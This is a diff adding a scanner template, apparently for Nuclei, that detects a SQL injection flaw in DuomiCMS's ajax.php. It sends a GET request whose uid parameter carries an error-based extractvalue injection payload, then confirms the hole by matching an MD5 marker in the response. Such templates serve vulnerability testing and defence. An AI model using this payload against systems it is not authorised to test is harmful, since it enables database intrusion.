@@ -1,0 +1,19 @@
+id: duomicms-sqli
+info:
+    name: duomicms-sqli
+    author: xlens
+    severity: high
+    reference:
+        - https://xz.aliyun.com/t/2828
+    tags: xlens-seed,duomicms-sqli
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/duomiphp/ajax.php?action=addfav&id=1&uid=1%20and%20extractvalue(1,concat_ws(1,1,md5(2000000005)))'
+      matchers-condition: and
+      matchers:
+        - type: word
+          part: body
+          words:
+            - fc9bdfb86bae5c322bae5acd78760935
